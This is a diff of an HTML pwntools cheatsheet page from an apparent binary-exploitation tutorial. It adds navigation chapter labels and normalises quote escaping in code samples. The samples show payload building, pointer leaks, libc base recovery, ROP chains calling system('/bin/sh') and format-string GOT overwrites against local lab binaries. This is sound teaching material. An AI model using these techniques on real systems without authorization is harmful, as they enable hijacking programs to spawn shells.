@@ -36,7 +36,7 @@
     <aside class="sidebar" id="sidebar" aria-label="Tutorial navigation">
       <label class="nav-filter-label" for="nav-filter">Find a page</label>
       <input class="nav-filter" id="nav-filter" type="search" placeholder="Filter topics…" autocomplete="off">
-      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span></a><a class="nav-link" href="format-string.html"><span>Format strings</span></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link active" href="pwntools.html" aria-current="page"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
+      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span><small>Chapter 1</small></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span><small>Chapter 2</small></a><a class="nav-link" href="format-string.html"><span>Format strings</span><small>Chapter 3</small></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span><small>Chapter 4</small></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span><small>Chapter 5</small></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span><small>Practice</small></a><a class="nav-link" href="capstone.html"><span>Capstone: stripped PIE</span><small>Capstone</small></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link active" href="pwntools.html" aria-current="page"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
       <div class="sidebar-note"><strong>Stuck on a crash?</strong><br>Open the chapter, inspect the target, then ask for a hint.</div>
     </aside>
     <main class="content" id="content">
@@ -54,16 +54,16 @@
 </code></pre></div>
 
 <h2 id="context-architecture-and-logging">Context, architecture, and logging<a class="headerlink" href="#context-architecture-and-logging" title="Permanent link">&para;</a></h2>
-<div class="highlight"><pre><span></span><code><span class="n">elf</span> <span class="o">=</span> <span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./vuln&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>  <span class="c1"># also sets arch/bits/endian</span>
+<div class="highlight"><pre><span></span><code><span class="n">elf</span> <span class="o">=</span> <span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./vuln'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>  <span class="c1"># also sets arch/bits/endian</span>
 
-<span class="n">context</span><span class="o">.</span><span class="n">clear</span><span class="p">(</span><span class="n">arch</span><span class="o">=</span><span class="s1">&#39;amd64&#39;</span><span class="p">,</span> <span class="n">os</span><span class="o">=</span><span class="s1">&#39;linux&#39;</span><span class="p">,</span> <span class="n">endian</span><span class="o">=</span><span class="s1">&#39;little&#39;</span><span class="p">)</span>
+<span class="n">context</span><span class="o">.</span><span class="n">clear</span><span class="p">(</span><span class="n">arch</span><span class="o">=</span><span class="s1">'amd64'</span><span class="p">,</span> <span class="n">os</span><span class="o">=</span><span class="s1">'linux'</span><span class="p">,</span> <span class="n">endian</span><span class="o">=</span><span class="s1">'little'</span><span class="p">)</span>
 <span class="n">context</span><span class="o">.</span><span class="n">bits</span> <span class="o">=</span> <span class="mi">64</span>                 <span class="c1"># normally inferred from context.binary</span>
-<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>        <span class="c1"># error, warning, info, debug</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">'info'</span>        <span class="c1"># error, warning, info, debug</span>
 <span class="n">context</span><span class="o">.</span><span class="n">timeout</span> <span class="o">=</span> <span class="mi">2</span>               <span class="c1"># default tube timeout in seconds</span>
 
-<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;entry: </span><span class="si">{</span><span class="n">elf</span><span class="o">.</span><span class="n">entry</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
-<span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;libc base: </span><span class="si">{</span><span class="n">libc</span><span class="o">.</span><span class="n">address</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
-<span class="n">log</span><span class="o">.</span><span class="n">debug</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;sending </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span><span class="si">}</span><span class="s1"> bytes&#39;</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">'entry: </span><span class="si">{</span><span class="n">elf</span><span class="o">.</span><span class="n">entry</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">'</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="sa">f</span><span class="s1">'libc base: </span><span class="si">{</span><span class="n">libc</span><span class="o">.</span><span class="n">address</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">'</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">debug</span><span class="p">(</span><span class="sa">f</span><span class="s1">'sending </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span><span class="si">}</span><span class="s1"> bytes'</span><span class="p">)</span>
 </code></pre></div>
 
 <table>
@@ -104,32 +104,32 @@
 <h2 id="starting-targets">Starting targets<a class="headerlink" href="#starting-targets" title="Permanent link">&para;</a></h2>
 <div class="highlight"><pre><span></span><code><span class="c1"># Local process; argv[0] is the executable path.</span>
 <span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">])</span>
-<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">,</span> <span class="s1">&#39;argument1&#39;</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="s1">&#39;/tmp&#39;</span><span class="p">,</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="o">**</span><span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="p">,</span> <span class="s1">&#39;FOO&#39;</span><span class="p">:</span> <span class="s1">&#39;bar&#39;</span><span class="p">})</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">,</span> <span class="s1">'argument1'</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="s1">'/tmp'</span><span class="p">,</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="o">**</span><span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="p">,</span> <span class="s1">'FOO'</span><span class="p">:</span> <span class="s1">'bar'</span><span class="p">})</span>
 
 <span class="c1"># Force a supplied libc for a compatible local lab binary/loader.</span>
-<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">],</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="o">**</span><span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="p">,</span> <span class="s1">&#39;LD_PRELOAD&#39;</span><span class="p">:</span> <span class="n">libc</span><span class="o">.</span><span class="n">path</span><span class="p">})</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">],</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="o">**</span><span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="p">,</span> <span class="s1">'LD_PRELOAD'</span><span class="p">:</span> <span class="n">libc</span><span class="o">.</span><span class="n">path</span><span class="p">})</span>
 
 <span class="c1"># Explicitly authorized TCP lab service.</span>
-<span class="n">io</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s1">&#39;127.0.0.1&#39;</span><span class="p">,</span> <span class="mi">31337</span><span class="p">)</span>
-<span class="n">io</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s1">&#39;localhost&#39;</span><span class="p">,</span> <span class="mi">31337</span><span class="p">,</span> <span class="n">ssl</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>  <span class="c1"># only if the lab serves TLS</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s1">'127.0.0.1'</span><span class="p">,</span> <span class="mi">31337</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s1">'localhost'</span><span class="p">,</span> <span class="mi">31337</span><span class="p">,</span> <span class="n">ssl</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>  <span class="c1"># only if the lab serves TLS</span>
 </code></pre></div>
 
 <p>Use <code>import os</code> when constructing <code>env</code> as above. <code>process(..., aslr=False)</code> requests ASLR disablement for the child; <code>aslr=True</code> leaves it enabled. Do not confuse this switch with the remote system's ASLR state.</p>
 <h3 id="gdb">GDB<a class="headerlink" href="#gdb" title="Permanent link">&para;</a></h3>
 <div class="highlight"><pre><span></span><code><span class="c1"># Start a local process under GDB through gdbserver.</span>
-<span class="n">io</span> <span class="o">=</span> <span class="n">gdb</span><span class="o">.</span><span class="n">debug</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">],</span> <span class="n">gdbscript</span><span class="o">=</span><span class="s1">&#39;&#39;&#39;</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">gdb</span><span class="o">.</span><span class="n">debug</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">],</span> <span class="n">gdbscript</span><span class="o">=</span><span class="s1">'''</span>
 <span class="s1">set pagination off</span>
 <span class="s1">break main</span>
 <span class="s1">continue</span>
-<span class="s1">&#39;&#39;&#39;</span><span class="p">)</span>
+<span class="s1">'''</span><span class="p">)</span>
 
 <span class="c1"># Alternatively, start normally and attach a separate debugger.</span>
 <span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">])</span>
-<span class="n">gdb</span><span class="o">.</span><span class="n">attach</span><span class="p">(</span><span class="n">io</span><span class="p">,</span> <span class="n">exe</span><span class="o">=</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">,</span> <span class="n">gdbscript</span><span class="o">=</span><span class="s1">&#39;&#39;&#39;</span>
+<span class="n">gdb</span><span class="o">.</span><span class="n">attach</span><span class="p">(</span><span class="n">io</span><span class="p">,</span> <span class="n">exe</span><span class="o">=</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">,</span> <span class="n">gdbscript</span><span class="o">=</span><span class="s1">'''</span>
 <span class="s1">set pagination off</span>
 <span class="s1">break main</span>
 <span class="s1">continue</span>
-<span class="s1">&#39;&#39;&#39;</span><span class="p">)</span>
+<span class="s1">'''</span><span class="p">)</span>
 </code></pre></div>
 
 <ul>
@@ -212,8 +212,8 @@
 </tr>
 </tbody>
 </table>
-<div class="highlight"><pre><span></span><code><span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;name: &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;pwner&#39;</span><span class="p">)</span>
-<span class="n">banner</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;choice: &#39;</span><span class="p">)</span>
+<div class="highlight"><pre><span></span><code><span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'name: '</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'pwner'</span><span class="p">)</span>
+<span class="n">banner</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">'choice: '</span><span class="p">)</span>
 <span class="n">line</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(</span><span class="n">keepends</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
 <span class="n">raw8</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">8</span><span class="p">)</span>
 <span class="n">io</span><span class="o">.</span><span class="n">timeout</span> <span class="o">=</span> <span class="mf">0.5</span>
@@ -228,11 +228,11 @@
 <span class="n">address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">8</span><span class="p">))</span>
 
 <span class="c1"># Common six-byte x86-64 userspace pointer leak; zero-extend explicitly.</span>
-<span class="n">address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">6</span><span class="p">)</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">6</span><span class="p">)</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'</span><span class="se">\x00</span><span class="s1">'</span><span class="p">))</span>
 
 <span class="c1"># Hex helpers.</span>
-<span class="n">blob</span> <span class="o">=</span> <span class="n">unhex</span><span class="p">(</span><span class="s1">&#39;414243&#39;</span><span class="p">)</span>       <span class="c1"># b&#39;ABC&#39;</span>
-<span class="n">text</span> <span class="o">=</span> <span class="n">enhex</span><span class="p">(</span><span class="n">blob</span><span class="p">)</span>            <span class="c1"># &#39;414243&#39;</span>
+<span class="n">blob</span> <span class="o">=</span> <span class="n">unhex</span><span class="p">(</span><span class="s1">'414243'</span><span class="p">)</span>       <span class="c1"># b'ABC'</span>
+<span class="n">text</span> <span class="o">=</span> <span class="n">enhex</span><span class="p">(</span><span class="n">blob</span><span class="p">)</span>            <span class="c1"># '414243'</span>
 </code></pre></div>
 
 <p>Do not decode binary pointers as UTF-8. Do not use <code>int.from_bytes</code> on a textual hex leak; parse textual leaks with <code>int(..., 16)</code> and fixed binary leaks with <code>u32</code>/<code>u64</code>.</p>
@@ -276,16 +276,16 @@
 </tbody>
 </table>
 <div class="highlight"><pre><span></span><code><span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
-    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">16</span><span class="p">,</span>
+    <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="mi">16</span><span class="p">,</span>
     <span class="mh">0xdeadbeef</span><span class="p">,</span>                 <span class="c1"># packed at context.word_size</span>
     <span class="n">p64</span><span class="p">(</span><span class="mh">0x401234</span><span class="p">),</span>              <span class="c1"># always eight bytes</span>
 <span class="p">)</span>
 
 <span class="c1"># Dictionary keys are byte offsets, not list indices.</span>
 <span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
-    <span class="mi">0</span><span class="p">:</span>  <span class="sa">b</span><span class="s1">&#39;header&#39;</span><span class="p">,</span>
+    <span class="mi">0</span><span class="p">:</span>  <span class="sa">b</span><span class="s1">'header'</span><span class="p">,</span>
     <span class="mi">16</span><span class="p">:</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">),</span>
-<span class="p">},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="p">,</span> <span class="n">length</span><span class="o">=</span><span class="mi">64</span><span class="p">)</span>
+<span class="p">},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">'A'</span><span class="p">,</span> <span class="n">length</span><span class="o">=</span><span class="mi">64</span><span class="p">)</span>
 
 <span class="c1"># fit is convenient when unmatched space should be a cyclic pattern.</span>
 <span class="n">payload</span> <span class="o">=</span> <span class="n">fit</span><span class="p">({</span><span class="mi">40</span><span class="p">:</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">)})</span>
@@ -303,11 +303,11 @@
 
 <p>Use <code>n=4</code> for classic i386 and normally <code>n=8</code> for amd64. For a saved return-address overwrite, read the would-be return address from the stack at the crash; <code>core.rip</code> may instead be a <code>ret</code> gadget or a noncanonical fault address.</p>
 <h2 id="elf-symbols-gotplt-and-bases">ELF symbols, GOT/PLT, and bases<a class="headerlink" href="#elf-symbols-gotplt-and-bases" title="Permanent link">&para;</a></h2>
-<div class="highlight"><pre><span></span><code><span class="n">elf</span>  <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./vuln&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
-<span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./libc.so.6&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<div class="highlight"><pre><span></span><code><span class="n">elf</span>  <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./vuln'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./libc.so.6'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
 
-<span class="n">main</span>      <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span>          <span class="c1"># or elf.sym[&#39;main&#39;]</span>
-<span class="n">win</span>       <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">&#39;win&#39;</span><span class="p">]</span>
+<span class="n">main</span>      <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span>          <span class="c1"># or elf.sym['main']</span>
+<span class="n">win</span>       <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">'win'</span><span class="p">]</span>
 <span class="n">puts_got</span>  <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span>
 <span class="n">puts_plt</span>  <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">plt</span><span class="o">.</span><span class="n">puts</span>
 <span class="n">bss</span>       <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">bss</span><span class="p">()</span>             <span class="c1"># .bss address; elf.bss(0x100) adds an offset</span>
@@ -362,7 +362,7 @@
 <span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="mi">0</span>
 <span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">leaked_puts</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span>
 <span class="n">system</span> <span class="o">=</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">system</span>
-<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">'/bin/sh</span><span class="se">\x00</span><span class="s1">'</span><span class="p">))</span>
 </code></pre></div>
 
 <p>For PIE/shared objects, unrelocated symbol values are offsets from the load base. Set <code>address</code> <strong>before</strong> constructing ROP chains or resolving <code>/bin/sh</code>. Non-PIE executable symbols already contain their fixed virtual addresses; setting <code>elf.address</code> is unnecessary.</p>
@@ -372,8 +372,8 @@
 
 <h2 id="rop">ROP<a class="headerlink" href="#rop" title="Permanent link">&para;</a></h2>
 <div class="highlight"><pre><span></span><code><span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>                    <span class="c1"># ROP([elf, libc]) searches several objects</span>
-<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span>
-<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'pop rdi'</span><span class="p">,</span> <span class="s1">'ret'</span><span class="p">])</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'ret'</span><span class="p">])</span>
 <span class="k">assert</span> <span class="n">pop_rdi</span> <span class="ow">is</span> <span class="ow">not</span> <span class="kc">None</span> <span class="ow">and</span> <span class="n">ret</span> <span class="ow">is</span> <span class="ow">not</span> <span class="kc">None</span>
 
 <span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span><span class="p">,</span> <span class="p">[</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span><span class="p">])</span>
@@ -381,7 +381,7 @@
 <span class="n">chain</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">chain</span><span class="p">()</span>
 <span class="nb">print</span><span class="p">(</span><span class="n">rop</span><span class="o">.</span><span class="n">dump</span><span class="p">())</span>
 
-<span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span><span class="mi">72</span><span class="p">:</span> <span class="p">[</span><span class="n">ret</span><span class="o">.</span><span class="n">address</span><span class="p">,</span> <span class="n">chain</span><span class="p">]},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span><span class="mi">72</span><span class="p">:</span> <span class="p">[</span><span class="n">ret</span><span class="o">.</span><span class="n">address</span><span class="p">,</span> <span class="n">chain</span><span class="p">]},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">'A'</span><span class="p">)</span>
 </code></pre></div>
 
 <table>
@@ -425,8 +425,8 @@
 <p>Build <code>ROP(libc)</code> <strong>after</strong> setting <code>libc.address</code>. On amd64, <code>rop.call</code> supplies register arguments according to the ABI; a standalone <code>ret</code> is often inserted for 16-byte stack alignment before <code>system</code>. Verify alignment against the actual crash and libc rather than adding gadgets blindly.</p>
 <div class="highlight"><pre><span></span><code><span class="c1"># Stage 2 example, after libc.address has been recovered.</span>
 <span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">libc</span><span class="p">)</span>
-<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
-<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">'/bin/sh</span><span class="se">\x00</span><span class="s1">'</span><span class="p">))</span>
 <span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">system</span><span class="p">,</span> <span class="p">[</span><span class="n">bin_sh</span><span class="p">])</span>
 <span class="n">stage2</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span><span class="n">ret</span><span class="p">,</span> <span class="n">rop</span><span class="o">.</span><span class="n">chain</span><span class="p">())</span>
 </code></pre></div>
@@ -434,12 +434,12 @@
 <h2 id="format-strings">Format strings<a class="headerlink" href="#format-strings" title="Permanent link">&para;</a></h2>
 <h3 id="direct-payload-generation">Direct payload generation<a class="headerlink" href="#direct-payload-generation" title="Permanent link">&para;</a></h3>
 <div class="highlight"><pre><span></span><code><span class="c1"># offset = argument index at which the beginning of our input is consumed.</span>
-<span class="c1"># numbwritten = bytes printed before this payload&#39;s writes begin.</span>
+<span class="c1"># numbwritten = bytes printed before this payload's writes begin.</span>
 <span class="n">payload</span> <span class="o">=</span> <span class="n">fmtstr_payload</span><span class="p">(</span>
     <span class="n">offset</span><span class="o">=</span><span class="mi">6</span><span class="p">,</span>
     <span class="n">writes</span><span class="o">=</span><span class="p">{</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">exit</span><span class="p">:</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">},</span>
     <span class="n">numbwritten</span><span class="o">=</span><span class="mi">0</span><span class="p">,</span>
-    <span class="n">write_size</span><span class="o">=</span><span class="s1">&#39;short&#39;</span><span class="p">,</span>           <span class="c1"># &#39;byte&#39;, &#39;short&#39;, or &#39;int&#39;</span>
+    <span class="n">write_size</span><span class="o">=</span><span class="s1">'short'</span><span class="p">,</span>           <span class="c1"># 'byte', 'short', or 'int'</span>
 <span class="p">)</span>
 <span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
 </code></pre></div>
@@ -453,17 +453,17 @@
     <span class="k">return</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span>
 
 <span class="n">fmt</span> <span class="o">=</span> <span class="n">FmtStr</span><span class="p">(</span><span class="n">execute_fmt</span><span class="p">)</span>
-<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;format offset: </span><span class="si">{</span><span class="n">fmt</span><span class="o">.</span><span class="n">offset</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">'format offset: </span><span class="si">{</span><span class="n">fmt</span><span class="o">.</span><span class="n">offset</span><span class="si">}</span><span class="s1">'</span><span class="p">)</span>
 <span class="n">fmt</span><span class="o">.</span><span class="n">execute_writes</span><span class="p">({</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">exit</span><span class="p">:</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">})</span>
 </code></pre></div>
 
 <p><code>FmtStr</code> invokes the oracle repeatedly. Its callback must return all output needed for each probe, and ASLR/state must remain compatible across probes. For a persistent process, return output through a unique marker instead of <code>recvall()</code>.</p>
 <h2 id="sigreturn-oriented-programming">Sigreturn-oriented programming<a class="headerlink" href="#sigreturn-oriented-programming" title="Permanent link">&para;</a></h2>
